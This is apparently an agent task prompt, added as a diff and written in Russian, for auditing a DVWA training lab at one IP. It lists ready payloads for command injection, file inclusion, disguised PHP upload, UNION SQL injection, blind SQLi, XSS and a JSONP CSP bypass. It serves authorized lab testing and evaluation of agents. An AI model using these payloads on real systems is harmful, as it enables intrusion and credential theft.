@@ -1,0 +1,41 @@
+Миссия: аудит учебного стенда DVWA на уровне high.
+
+Цель: http://194.247.183.45:8081
+Разрешён только этот хост и порт. HTTPS и порт 443 запрещены.
+
+Сессия уже открыта: admin, уровень high, cookie jar /tmp/c.txt.
+Каждый запрос — с cookie: curl -s -b /tmp/c.txt -c /tmp/c.txt 'URL'
+Первый шаг — проверка: curl -s -b /tmp/c.txt 'http://194.247.183.45:8081/index.php' | grep -o Logout
+
+Каждый ответ curl начинается строкой [EVID req_... status]. Это id улики.
+Не выдумывай req_ id: бери только напечатанный.
+
+Шаг 2. Пройди модули по списку. На каждый — не больше 2 запросов, потом идёшь дальше.
+
+brute:   GET /vulnerabilities/brute/ → возьми user_token; POST
+         username=admin&password=password&Login=Login&user_token=ТОКЕН
+exec:    POST ip=127.0.0.1|id&Submit=Submit (токена нет)
+csrf:    GET /vulnerabilities/csrf/ — в форме есть user_token? Пароль не менять.
+fi:      GET /vulnerabilities/fi/?page=file:///var/www/html/hackable/flags/fi.php
+upload:  printf 'GIF89a<?php echo 7; ?>' > /tmp/p.php
+         POST -F 'uploaded=@/tmp/p.php;type=image/jpeg' -F 'Upload=Upload' /vulnerabilities/upload/
+sqli:    POST /vulnerabilities/sqli/session-input.php
+         id=1' UNION SELECT user,password FROM users-- - , затем GET /vulnerabilities/sqli/
+sqli_blind: GET /vulnerabilities/sqli_blind/ с cookie id=1' AND '1'='1 и id=1' AND '1'='2
+xss_r:   GET /vulnerabilities/xss_r/?name=<script>alert(1)</script>
+xss_s:   POST txtName=<script>alert(1)</script>&mtxMessage=hi&btnSign=Sign+Guestbook
+xss_d:   GET /vulnerabilities/xss_d/?default=<script>alert(1)</script>
+csp:     GET /vulnerabilities/csp/source/jsonp.php?callback=alert(1)
+javascript: вычисли token и POST phrase=XX&token=ВЫЧИСЛЕННЫЙ&send=Submit
+weak_id: POST /vulnerabilities/weak_id/ Generate=Generate → посмотри Set-Cookie dvwaSession
+
+Формат: один ход — один вызов bash. Текст только в финале. Всего до 45 ходов.
+
+Уязвим — зарегистрируй report_vulnerability (title, description, severity,
+cvss_score, cwe_id, endpoint, poc, steps_to_reproduce, evidence_request_ids —
+массив реальных id из строк [EVID ...]). Улика должна быть снята с того же
+пути, что в endpoint, иначе гейт отклонит регистрацию.
+Защищён — не регистрируй, отметь «закрыто».
+
+Финал: таблица «модуль | уязвим/закрыто | тип | severity | чем подтверждено».
+Готового списка уязвимостей нет: выводы только из твоих запросов.
